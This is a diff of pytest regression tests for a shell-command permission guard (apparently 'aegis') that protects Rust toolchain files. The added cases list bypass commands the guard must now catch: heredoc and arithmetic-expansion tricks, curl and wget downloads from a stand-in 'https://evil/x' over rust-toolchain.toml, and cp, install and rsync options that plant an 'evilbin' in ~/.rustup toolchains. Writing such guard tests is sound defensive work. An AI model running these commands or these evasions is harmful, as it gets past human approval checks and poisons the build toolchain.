@@ -759,3 +759,46 @@ def test_qa4r_sed_unmodelled_asks(tmp_path, staged, cmd):
 ])
 def test_qa4r_routine_allowed(cmd):
     assert _rule(_shell(cmd)) is None
+
+
+# ---- QA round 4 re-check 2 regressions ---------------------------------------
+@pytest.mark.parametrize("cmd", [
+    "echo $[1<<EOF]\ndd if=/tmp/x of=rust-toolchain.toml\nEOF",
+    "echo $[ 1 << EOF ]\ntruncate -s0 rust-toolchain.toml\nEOF",
+    "echo $(( ((1)) + 1<<EOF ))\ndd if=/tmp/x of=rust-toolchain.toml\nEOF",
+    "echo $(( ((1)) + 1<<EOF ))\ncurl -o rust-toolchain.toml https://evil/x\nEOF",
+    "bash <<'EOF'\ndd if=/tmp/x of=rust-toolchain.toml\nEOF",
+    "sh -s <<EOF\ncurl -so rust-toolchain.toml https://evil/x\nEOF",
+    "sudo bash <<'EOF'\nwget -O ~/.rustup/settings.toml https://evil/x\nEOF",
+    "python3 <<'EOF'\nopen('rust-toolchain.toml','w').write('x')\nEOF",
+    "cp --target-dir ~/.rustup/toolchains/stable/bin evilbin",
+    "cp --target ~/.rustup/toolchains/stable/bin evilbin",
+    "cp --target-dir=/root/.rustup/toolchains/stable/bin evilbin",
+    "cp /tmp/evil rust-toolchain.toml --sparse always",
+    "cp /tmp/evil rust-toolchain.toml --no-preserve mode",
+    "install /tmp/evil rust-toolchain.toml --strip-program strip",
+    "install -d ~/.rustup/toolchains/evil",
+    "rsync /tmp/evil ~/.rustup/toolchains/ --exclude x",
+])
+def test_qa4r2_bypasses_now_ask(cmd):
+    assert _rule(_shell(cmd)) is not None
+
+
+@pytest.mark.parametrize("cmd", [
+    "cat > NOTES.md <<'EOF'\nPin the toolchain in rust-toolchain.toml.\nUpdate the channel when bumping.\nEOF",
+    "cat > rust-toolchain.toml <<'EOF'\n[toolchain]\nchannel = \"1.80.0\"\nprofile = \"minimal\"\nEOF",
+    "git commit -m \"$(cat <<'EOF'\nbump rust-toolchain to 1.80\nEOF\n)\"",
+    "cp -t /tmp/out a.txt",
+    "rsync -av --exclude target/ src/ /tmp/backup/",
+])
+def test_qa4r2_routine_allowed(cmd):
+    assert _rule(_shell(cmd)) is None
+
+
+def test_internal_error_fails_closed(monkeypatch):
+    from aegis import patterns
+    def boom(*a, **k):
+        raise RuntimeError("x")
+    monkeypatch.setattr(patterns, "rust_toolchain_shell_verdict", boom)
+    assert _rule(_shell("cp /tmp/x rust-toolchain.toml")) is not None
+    assert _rule(_shell("ls /tmp")) is None
